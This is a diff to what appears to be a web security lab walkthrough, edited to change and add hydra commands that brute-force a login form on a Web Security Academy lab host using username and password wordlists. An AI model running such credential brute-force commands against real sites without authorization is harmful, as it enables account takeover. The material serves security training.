@@ -74,10 +74,15 @@
 
     6. Find out the password.
         ```sh
-        hydra -V -I -l *valid* -P passwords.txt uuid.web-security-academy.net https-post-form "/login:username=*valid*&password=^PASS^:Invalid username or password " 
+        hydra -l *valid* -P passwords.txt uuid.web-security-academy.net https-post-form "/login:username=*valid*&password=^PASS^:Invalid username or password " 
         ```
     7. Boom
 
+> NOTE:<br>
+> This is also an another longer option.
+>   ```
+    hydra -L usernames.txt -P passwords.txt uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=^PASS^:Invalid username or password."
+    ```
 
 </details>
 
